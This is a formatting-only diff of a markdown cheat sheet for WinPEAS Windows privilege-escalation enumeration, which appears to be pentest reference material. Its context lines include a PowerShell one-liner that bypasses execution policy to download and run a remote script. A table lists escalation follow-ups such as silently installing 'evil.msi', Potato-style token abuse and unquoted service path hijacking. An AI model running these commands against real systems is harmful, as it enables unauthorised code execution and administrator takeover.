@@ -39,7 +39,7 @@ powershell -ep bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://
 ## Key Enumeration Areas
 
 | Category | What's Checked | Critical Findings |
-| ----------|---|---|
+| ---------- | --- | --- |
 | **System Info** | Windows version, build, architecture, UAC | Unpatched OS, UAC disabled |
 | **Users & Groups** | Local admins, RDP users, group members | Overprivileged users, domain admins |
 | **Network** | Network adapters, firewall rules, listening ports | Cleartext protocols, open admin ports |
@@ -58,7 +58,7 @@ powershell -ep bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://
 ## Core Flags
 
 | Flag | Description |
-| ---|---|
+| --- | --- |
 | `quiet` | Print findings only, minimal output |
 | `-OutputFormat <format>` | HTML / CSV / TEXT (PowerShell only) |
 | `-FilePath <path>` | Save to file |
@@ -123,7 +123,7 @@ winpeas.exe > enum_full.txt
 ## High-Value Exploit Follow-Ups
 
 | Finding | Typical follow-up |
-|---|---|
+| --- | --- |
 | `AlwaysInstallElevated = 1` | Build MSI and execute with `msiexec /quiet /i evil.msi` |
 | `SeImpersonatePrivilege` | Check Potato-family techniques / PrintSpoofer-style abuse |
 | Unquoted service path | Drop executable in writable intermediate path and restart service |
